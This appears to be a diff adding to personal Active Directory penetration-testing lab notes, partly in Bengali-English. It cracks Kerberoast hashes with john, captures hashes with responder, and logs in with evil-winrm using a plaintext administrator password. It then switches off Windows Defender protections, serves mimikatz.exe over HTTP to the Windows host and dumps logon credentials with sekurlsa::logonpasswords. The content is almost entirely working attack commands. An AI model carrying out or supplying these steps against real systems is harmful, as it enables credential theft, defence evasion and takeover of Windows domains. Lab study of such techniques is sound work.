@@ -238,9 +238,68 @@ poi*8
 xyz123
 
 
+
 john --format=krb5tgs --wordlist=password.txt kerberoast-hashes.txt
 
 john --show kerberoast-hashes.txt
+
+
+
+
+
+## **credential dumping** ##
+
+##Kali Terminal
+
+sudo su
+responder -I eth0 -dwv
+
+##  **Windows 10-e **
+
+Win + R
+
+\\fakefolder\share
+
+## **Kali new tab**
+
+sudo su
+evil-winrm -i 192.168.10.1 -u Administrator -p 'poi*8'
+
+• Windows 10-er Start menu search Windows Defender
+
+•  Virus & threat protection -> Virus & threat protection settings-er Manage settings- click 
+
+toggle OFF:
+
+•	Real-time protection -> Off
+
+•	Cloud-delivered protection -> Off
+
+•	Tamper Protection -> Off
+
+## **Kali Terminal-e giye**
+
+sudo su
+
+mkdir -p /home/kali/Desktop/mimi
+cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe /home/kali/Desktop/mimi/
+cd /home/kali/Desktop/mimi
+python3 -m http.server 8000
+
+## **Win browser**
+
+http://192.168.10.3:8000
+
+•	click mimikatz.exe
+
+•	Windows 10- --Downloads folder----mimikatz.exe- ----right-click---Run as administrator.
+
+privilege::debug
+
+sekurlsa::logonpasswords
+
+https://github.com/ParrotSec/mimikatz
+
 
 
 
